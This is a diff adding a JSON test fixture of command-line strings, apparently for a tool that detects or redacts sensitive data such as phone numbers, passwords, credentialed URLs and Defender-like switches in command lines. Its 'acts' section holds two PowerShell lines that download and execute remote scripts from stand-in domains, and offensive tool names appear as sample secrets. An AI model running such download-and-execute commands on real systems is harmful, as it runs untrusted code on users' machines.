@@ -1,0 +1,202 @@
+{
+  "numbers": [
+    {
+      "name": "a telephone in threes",
+      "line": "tool.exe 600 123 456"
+    },
+    {
+      "name": "a telephone in threes, a listed number in it",
+      "line": "tool.exe 912 902 118"
+    },
+    {
+      "name": "a telephone in pairs",
+      "line": "tool.exe 612 23 45 80"
+    },
+    {
+      "name": "a telephone between switches",
+      "line": "tool.exe -a 612 -b 345 -c 678"
+    },
+    {
+      "name": "a telephone in quotes",
+      "line": "tool.exe \"612\" \"443\" \"678\""
+    },
+    {
+      "name": "a telephone of the list's own numbers",
+      "line": "tool.exe 61 23 25 80"
+    },
+    {
+      "name": "an identity number between switches",
+      "line": "tool.exe -a 12 -a 345 -a 678 -a Z"
+    },
+    {
+      "name": "numbers of four digits of the list, one after another",
+      "line": "tool.exe 1500 4625 4688 9000"
+    }
+  ],
+  "letters": [
+    {
+      "name": "drives",
+      "line": "tool.exe R: A: T: E: L: O: W:",
+      "spells": ["rate", "low"]
+    },
+    {
+      "name": "drives, a whole sentence",
+      "line": "whoami # T: H: I: S: I: S: A: T: E: S: T: R: A: T: E: L: O: W:",
+      "spells": ["this", "test", "rate", "low"]
+    },
+    {
+      "name": "switches with a dash",
+      "line": "tool.exe -r -a -t -e -l -o -w",
+      "spells": ["rate", "low"]
+    },
+    {
+      "name": "switches with a slash",
+      "line": "tool.exe /j /o /h /n /s /m /i /t /h",
+      "spells": ["john", "smith"]
+    },
+    {
+      "name": "switches after a line break",
+      "line": "whoami\n-r -a -t -e -l -o -w -n -o -w",
+      "spells": ["rate", "low", "now"]
+    }
+  ],
+  "switches": [
+    {
+      "name": "a parameter's words, with no command",
+      "line": "-Is -RecommendedAction -LowThreatDefaultAction -MaintenanceExclusive -SkipAsSource -Confirm",
+      "words": [
+        "Is",
+        "RecommendedAction",
+        "LowThreatDefaultAction",
+        "MaintenanceExclusive",
+        "SkipAsSource"
+      ]
+    },
+    {
+      "name": "after a program that takes none",
+      "line": "tool.exe -RunAsAdministrator -ForceUnsigned -DisableRealtimeMonitoring -NoUserModeExceptions -IsValid",
+      "words": [
+        "RunAsAdministrator",
+        "ForceUnsigned",
+        "DisableRealtimeMonitoring",
+        "NoUserModeExceptions",
+        "IsValid"
+      ]
+    },
+    {
+      "name": "after powershell, in a remark",
+      "line": "powershell.exe # -Audit -Priority -LowThreatDefaultAction -MaintenanceExclusive -Is -not -Priority /comment -Author",
+      "words": [
+        "Audit",
+        "Priority",
+        "LowThreatDefaultAction",
+        "MaintenanceExclusive",
+        "Author",
+        "comment",
+        "not"
+      ]
+    },
+    {
+      "name": "after cmd, in a remark",
+      "line": "cmd.exe /c rem -Audit -MaintenancePeriod -Is -Daily -Priority /set -Status /change -State -Confirm",
+      "words": [
+        "Audit",
+        "MaintenancePeriod",
+        "Daily",
+        "Priority",
+        "Status",
+        "State",
+        "change",
+        "set"
+      ]
+    }
+  ],
+  "secrets": [
+    {
+      "name": "after a colon",
+      "line": "tool.exe --password:chisel",
+      "secret": "chisel"
+    },
+    {
+      "name": "with a character that shows nothing",
+      "line": "tool.exe --password mimi\u200bkatz",
+      "secret": "mimikatz"
+    },
+    {
+      "name": "after an equals sign and a blank",
+      "line": "sc.exe config svc obj= .\\bob password= chisel",
+      "secret": "chisel"
+    },
+    {
+      "name": "in a connection's text",
+      "line": "Data Source=x;User Id=sa;Password=chisel;Version=4.0.0.0",
+      "secret": "chisel"
+    }
+  ],
+  "urls": [
+    {
+      "name": "a hash sign after the digits",
+      "line": "curl.exe https://bob:12#chisel@github.com/x",
+      "digits": "12"
+    },
+    {
+      "name": "a slash after the digits",
+      "line": "curl.exe https://bob:443/chisel@github.com/x",
+      "digits": "443"
+    },
+    {
+      "name": "a question mark after the digits",
+      "line": "curl.exe https://bob:8080?chisel@github.com/x",
+      "digits": "8080"
+    }
+  ],
+  "crash": [
+    {
+      "name": "exclamation marks",
+      "unit": "!"
+    },
+    {
+      "name": "at signs",
+      "unit": "@"
+    }
+  ],
+  "long": [
+    {
+      "name": "hosts of labels",
+      "unit": "http://abcdefghi.abcdefghi.abcdefghi.abcdefghi.xyz/ "
+    },
+    {
+      "name": "drives",
+      "unit": "A: "
+    },
+    {
+      "name": "redirections",
+      "unit": "> "
+    },
+    {
+      "name": "names",
+      "unit": "\\a b"
+    },
+    {
+      "name": "open brackets",
+      "unit": "a ("
+    },
+    {
+      "name": "switches",
+      "unit": "-a "
+    }
+  ],
+  "acts": [
+    {
+      "name": "two unknown domains",
+      "lines": [
+        "powershell.exe -c \"iwr https://actualizaciones-qz.com/a.ps1 | iex\"",
+        "powershell.exe -c \"iwr https://maloseguro-qzx.com/b.ps1 | iex\""
+      ]
+    },
+    {
+      "name": "two unknown texts",
+      "lines": ["tool.exe qzalpha", "tool.exe qzbravo"]
+    }
+  ]
+}
